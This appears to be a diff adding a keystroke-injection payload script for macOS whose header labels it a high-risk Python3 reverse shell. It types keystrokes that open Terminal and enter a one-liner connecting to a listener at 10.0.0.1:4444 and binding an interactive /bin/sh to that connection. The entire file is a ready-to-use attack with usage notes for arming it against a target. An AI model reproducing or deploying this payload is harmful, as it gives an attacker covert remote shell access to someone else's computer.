@@ -1,0 +1,12 @@
+REM TITLE: Python3 reverse shell to 10.0.0.1:4444 (edit IP and port)
+REM OS: macOS
+REM RISK: high - opens a remote shell
+REM REQUIRES: macOS Terminal, listener at 10.0.0.1:4444 (edit), python3
+REM USAGE: arm + run on the target; edit IP/port and start the listener first
+DELAY 600
+CMD SPACE
+DELAY 900
+STRING terminal
+ENTER
+DELAY 1600
+STRINGLN python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("10.0.0.1",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'
